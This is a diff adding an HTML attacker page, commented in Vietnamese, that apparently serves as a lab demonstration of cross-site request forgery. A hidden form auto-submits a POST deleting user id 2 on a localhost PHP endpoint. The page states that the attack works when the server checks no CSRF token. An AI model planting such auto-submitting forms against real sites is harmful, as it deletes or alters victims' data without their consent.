@@ -1,0 +1,22 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>Attacker (POST)</title></head>
+<body>
+<h3>Attacker page — POST CSRF demo</h3>
+<p>Mô phỏng: form auto-submit tới http://localhost:8085/delete_user.php (POST).</p>
+
+<form id="atk" action="http://localhost:8085/delete_user.php" method="post">
+  <!-- Thay id value nếu cần -->
+  <input type="hidden" name="id" value="2">
+</form>
+
+<script>
+  // Auto submit sau 1s để bạn có thời gian chuẩn bị
+  setTimeout(function(){
+    document.getElementById('atk').submit();
+  }, 1000);
+</script>
+
+<p>Nếu server chấp nhận POST xóa mà không kiểm tra CSRF token thì attack sẽ thành công.</p>
+</body>
+</html>
